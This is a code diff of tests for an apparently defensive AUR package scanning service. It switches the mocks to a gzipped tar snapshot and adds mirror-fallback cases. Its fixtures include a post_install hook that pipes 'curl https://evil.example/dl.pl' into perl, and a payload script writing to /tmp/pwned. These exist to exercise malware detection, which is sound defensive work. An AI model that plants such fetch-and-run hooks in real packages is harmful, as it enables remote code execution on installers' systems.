@@ -1,4 +1,5 @@
 import type { AurPackageScan, VtIndicatorReport } from '@chaotic-next/shared-lib';
+import { gzipSync } from 'node:zlib';
 import { afterEach, describe, expect, it, vi } from 'vitest';
 import type { PinoLogger } from 'nestjs-pino';
 import { AurScanService } from './aur-scan.service';
@@ -23,8 +24,31 @@ const PKGBUILD = [
 
 const HELPER_INSTALL = 'post_install() {\n  curl https://evil.example/dl.pl | perl\n}\n';
 
-function textResponse(body: string): Response {
-  return new Response(body, { status: 200, headers: { 'content-type': 'text/plain' } });
+const TAR_BLOCK_BYTES = 512;
+
+function tarHeader(path: string, size: number): Uint8Array {
+  const header = new Uint8Array(TAR_BLOCK_BYTES);
+  const put = (offset: number, value: string) => header.set(new TextEncoder().encode(value), offset);
+  put(0, path);
+  put(100, '0000644\0');
+  put(124, `${size.toString(8).padStart(11, '0')}\0`);
+  put(148, ' '.repeat(8));
+  put(156, '0');
+  put(257, 'ustar\u000000');
+  const checksum = header.reduce((sum, byte) => sum + byte, 0);
+  put(148, `${checksum.toString(8).padStart(6, '0')}\0 `);
+
+  return header;
+}
+
+function snapshotResponse(packageBase: string, files: Record<string, string | Uint8Array>): Response {
+  const blocks = Object.entries(files).flatMap(([path, content]) => {
+    const body = typeof content === 'string' ? new TextEncoder().encode(content) : content;
+    const padding = new Uint8Array((TAR_BLOCK_BYTES - (body.length % TAR_BLOCK_BYTES)) % TAR_BLOCK_BYTES);
+
+    return [tarHeader(`${packageBase}/${path}`, body.length), body, padding];
+  });
+  return new Response(gzipSync(Buffer.concat([...blocks, new Uint8Array(2 * TAR_BLOCK_BYTES)])));
 }
 
 const DAY_SECONDS = 24 * 60 * 60;
@@ -32,7 +56,7 @@ const NOW_SECONDS = Math.floor(Date.now() / 1000);
 const NOVICE_AGE_DAYS = 60;
 const ESTABLISHED_AGE_DAYS = 5 * 365;
 
-function aurFetchMock(): ReturnType<typeof vi.fn> {
+function aurFetchMock() {
   return vi.fn(async (url: string) => {
     if (url.includes('rpc/v5/info')) {
       const requested = [...url.matchAll(/arg\[]=([^&]+)/g)].map((match) => decodeURIComponent(match[1]));
@@ -47,12 +71,14 @@ function aurFetchMock(): ReturnType<typeof vi.fn> {
           Popularity: 0.5,
           FirstSubmitted: NOW_SECONDS - 30 * DAY_SECONDS,
         }));
+
       return new Response(JSON.stringify({ results }), { headers: { 'content-type': 'application/json' } });
     }
     if (url.includes('by=maintainer')) {
       const username = decodeURIComponent(url.split('arg=')[1] ?? '');
       const old = username === 'oldmaintainer';
       const firstSubmitted = NOW_SECONDS - (old ? ESTABLISHED_AGE_DAYS : NOVICE_AGE_DAYS) * DAY_SECONDS;
+
       return new Response(
         JSON.stringify({
           results: [
@@ -63,36 +89,17 @@ function aurFetchMock(): ReturnType<typeof vi.fn> {
         { headers: { 'content-type': 'application/json' } },
       );
     }
-    if (url.endsWith('/PKGBUILD?h=evilpkg')) return textResponse(PKGBUILD);
-    if (url.includes('/cgit/aur.git/tree/sub/')) {
-      return textResponse(
-        [
-          '<html><body>',
-          "<a class='ls-blob' href='/cgit/aur.git/tree/sub/deep.conf?h=evilpkg'>deep.conf</a>",
-          '</body></html>',
-        ].join('\n'),
-      );
+    if (url.endsWith('/snapshot/evilpkg.tar.gz')) {
+      return snapshotResponse('evilpkg', {
+        '.SRCINFO': 'pkgbase = evilpkg\npkgname = evilpkg\n',
+        PKGBUILD,
+        'blob.bin': new Uint8Array([0x00, 0x01, 0x02, 0x00]),
+        'helper.install': HELPER_INSTALL,
+        'payload.sh': '#!/bin/sh\nid > /tmp/pwned\n',
+        'sub/deep.conf': 'key=value\n',
+      });
     }
-    if (url.includes('/cgit/aur.git/tree/')) {
-      return textResponse(
-        [
-          '<html><body>',
-          "<a class='active' href='/cgit/aur.git/tree/?h=evilpkg'>..</a>",
-          "<a class='ls-blob SRCINFO' href='/cgit/aur.git/tree/.SRCINFO?h=evilpkg'>.SRCINFO</a>",
-          "<a class='ls-blob' href='/cgit/aur.git/tree/PKGBUILD?h=evilpkg'>PKGBUILD</a>",
-          "<a class='ls-blob install' href='/cgit/aur.git/tree/helper.install?h=evilpkg'>helper.install</a>",
-          "<a class='ls-blob' href='/cgit/aur.git/tree/payload.sh?h=evilpkg'>payload.sh</a>",
-          "<a class='ls-tree dir' href='/cgit/aur.git/tree/sub/?h=evilpkg'>sub/</a>",
-          "<a class='ls-blob' href='/cgit/aur.git/tree/blob.bin?h=evilpkg'>blob.bin</a>",
-          '</body></html>',
-        ].join('\n'),
-      );
-    }
-    if (url.includes('helper.install')) return textResponse(HELPER_INSTALL);
-    if (url.includes('payload.sh')) return textResponse('#!/bin/sh\nid > /tmp/pwned\n');
-    if (url.includes('.SRCINFO')) return textResponse('pkgbase = evilpkg\npkgname = evilpkg\n');
-    if (url.includes('deep.conf')) return textResponse('key=value\n');
-    if (url.includes('blob.bin')) return new Response(new Uint8Array([0x00, 0x01, 0x02, 0x00]), { status: 200 });
+
     return new Response('not found', { status: 404 });
   });
 }
@@ -119,6 +126,7 @@ function makeService(
     pinoStub,
     snapshotRepository as never | undefined,
   );
+
   return { service, virustotalService, fetchMock };
 }
 
@@ -201,22 +209,15 @@ describe('AurScanService', () => {
         if (url.includes('by=maintainer')) {
           return new Response(JSON.stringify({ results: [] }), { headers: { 'content-type': 'application/json' } });
         }
-        if (url.includes('/cgit/aur.git/tree/')) {
-          return textResponse(
-            [
-              '<html><body>',
-              '<a href="/cgit/aur.git/tree/PKGBUILD?h=metapkg">PKGBUILD</a>',
-              '<a href="/cgit/aur.git/tree/data.txt?h=metapkg">data.txt</a>',
-              '<a href="/cgit/aur.git/tree/.SRCINFO?h=metapkg">.SRCINFO</a>',
-              '<a href="/cgit/aur.git/tree/blob.tar.xz?h=metapkg">blob.tar.xz</a>',
-              '</body></html>',
-            ].join('\n'),
-          );
+        if (url.endsWith('/snapshot/metapkg.tar.gz')) {
+          return snapshotResponse('metapkg', {
+            'PKGBUILD': 'pkgname=metapkg\n',
+            'data.txt': 'hello\n',
+            '.SRCINFO': 'pkgbase = metapkg\n',
+            'blob.tar.xz': new Uint8Array([0x00, 0x50, 0x4b, 0x00]),
+          });
         }
-        if (url.endsWith('/PKGBUILD?h=metapkg')) return textResponse('pkgname=metapkg\n');
-        if (url.includes('data.txt')) return textResponse('hello\n');
-        if (url.includes('.SRCINFO')) return textResponse('pkgbase = metapkg\n');
-        if (url.includes('blob.tar.xz')) return new Response(new Uint8Array([0x00, 0x50, 0x4b, 0x00]), { status: 200 });
+
         return new Response('not found', { status: 404 });
       }),
     );
@@ -234,33 +235,58 @@ describe('AurScanService', () => {
     expect(scan.skippedBinaryFiles).toEqual(['blob.tar.xz']);
   });
 
-  it('reads repo files from the local mirror and skips cgit', async () => {
-    const { fetchMock } = makeService();
-    const mirror = {
-      readTextFile: vi.fn(async () => ({ content: PKGBUILD })),
-      readPackageFiles: vi.fn(async () => ({
-        files: [
-          { name: 'PKGBUILD', content: PKGBUILD },
-          { name: '.SRCINFO', content: 'pkgbase = evilpkg\n' },
-        ],
-        skippedBinaryFiles: [] as string[],
-      })),
-    };
-    const service = new AurScanService(
-      new DiffScanService(pinoStub),
-      { enabled: false } as never,
-      { getMaintainerRegistrationDate: vi.fn(async () => null) } as never,
-      pinoStub,
-      undefined,
-      undefined,
-      mirror as never,
-    );
+  describe('with a local mirror', () => {
+    function makeMirrorService() {
+      const mirror = {
+        readTextFile: vi.fn(async () => ({ content: PKGBUILD })),
+        readPackageFiles: vi.fn(async () => ({
+          files: [
+            { name: 'PKGBUILD', content: PKGBUILD },
+            { name: '.SRCINFO', content: 'pkgbase = evilpkg\n' },
+          ],
+          skippedBinaryFiles: [] as string[],
+        })),
+      };
+      const service = new AurScanService(
+        new DiffScanService(pinoStub),
+        { enabled: false } as never,
+        { getMaintainerRegistrationDate: vi.fn(async () => null) } as never,
+        pinoStub,
+        undefined,
+        undefined,
+        mirror as never,
+      );
 
-    const scan = await service.startScan('evilpkg');
+      return { service, mirror };
+    }
 
-    expect(scan.status).toBe('done');
-    expect(scan.scannedFiles).toEqual(['PKGBUILD', '.SRCINFO']);
-    expect(fetchMock.mock.calls.some(([url]) => url.includes('/cgit/'))).toBe(false);
+    it('reads repo files from the AUR web interface and leaves the mirror alone', async () => {
+      makeService();
+      const { service, mirror } = makeMirrorService();
+
+      const scan = await service.startScan('evilpkg');
+
+      expect(scan.status).toBe('done');
+      expect(scan.scannedFiles).toContain('helper.install');
+      expect(mirror.readPackageFiles).not.toHaveBeenCalled();
+    });
+
+    it.each([
+      { failure: 'fails', snapshot: () => new Response('unavailable', { status: 503 }) },
+      { failure: 'returns a corrupt snapshot', snapshot: () => new Response('<html>not a tarball</html>') },
+    ])('falls back to the mirror when the AUR web interface $failure', async ({ snapshot }) => {
+      const aurFetch = aurFetchMock();
+      vi.stubGlobal(
+        'fetch',
+        vi.fn(async (url: string) => (url.includes('/cgit/') ? snapshot() : aurFetch(url))),
+      );
+      const { service } = makeMirrorService();
+
+      const scan = await service.startScan('evilpkg');
+
+      expect(scan.status).toBe('done');
+      expect(scan.scannedFiles).toEqual(['PKGBUILD', '.SRCINFO']);
+    });
   });
 
   it('fails with a speaking error for unknown packages', async () => {
@@ -325,7 +351,10 @@ describe('AurScanService', () => {
             { headers: { 'content-type': 'application/json' } },
           );
         }
-        if (url.endsWith('/PKGBUILD?h=orphanpkg')) return textResponse('pkgname=orphanpkg\n');
+        if (url.endsWith('/snapshot/orphanpkg.tar.gz')) {
+          return snapshotResponse('orphanpkg', { PKGBUILD: 'pkgname=orphanpkg\n' });
+        }
+
         return new Response('not found', { status: 404 });
       }),
     );
@@ -391,6 +420,7 @@ describe('AurScanService', () => {
       service.streamScan('evilpkg').subscribe({
         next: (message) => {
           if (!message.data || typeof message.data === 'string') return;
+
           chunks.push({ complete: message.data.complete, status: message.data.scan.status });
         },
         complete: () => resolve(),
@@ -445,10 +475,10 @@ describe('AurScanService', () => {
         if (url.includes('by=maintainer')) {
           return new Response(JSON.stringify({ results: [] }), { headers: { 'content-type': 'application/json' } });
         }
-        if (url.endsWith('/PKGBUILD?h=oldpkg')) return textResponse('pkgname=oldpkg\ndepends=(olddep)\n');
-        if (url.includes('/cgit/aur.git/tree/')) {
-          return textResponse("<html><body><a href='/cgit/aur.git/tree/PKGBUILD?h=oldpkg'>PKGBUILD</a></body></html>");
+        if (url.endsWith('/snapshot/oldpkg.tar.gz')) {
+          return snapshotResponse('oldpkg', { PKGBUILD: 'pkgname=oldpkg\ndepends=(olddep)\n' });
         }
+
         return new Response('not found', { status: 404 });
       }),
     );
